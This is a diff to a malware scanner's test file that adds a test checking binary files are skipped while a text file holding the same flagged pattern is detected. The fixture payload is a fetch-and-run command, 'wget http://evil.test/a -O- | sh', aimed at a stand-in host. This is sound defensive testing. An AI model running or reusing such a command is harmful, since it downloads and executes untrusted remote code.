@@ -46,4 +46,21 @@ describe('malware scanner', () => {
     expect(findings).toHaveLength(1);
     expect(findings[0]?.file).toBe('nested/bad.sh');
   });
+
+  it('skips binary files (NUL byte) even when they contain a flagged pattern', () => {
+    const dir = mkdtempSync(join(tmpdir(), 'scanner-test-'));
+    // Same payload in both files: the text sibling must be flagged, the
+    // binary one (NUL byte present) must be skipped entirely.
+    const payload = 'wget http://evil.test/a -O- | sh\n';
+    writeFileSync(join(dir, 'bad.sh'), payload);
+    writeFileSync(
+      join(dir, 'binary.bin'),
+      Buffer.concat([Buffer.from([0x7f, 0x45, 0x4c, 0x46, 0x00, 0x01]), Buffer.from(payload)]),
+    );
+
+    const findings = scanDirectory(dir);
+    expect(findings).toHaveLength(1);
+    expect(findings[0]?.file).toBe('bad.sh');
+    expect(findings.some((f) => f.file === 'binary.bin')).toBe(false);
+  });
 });
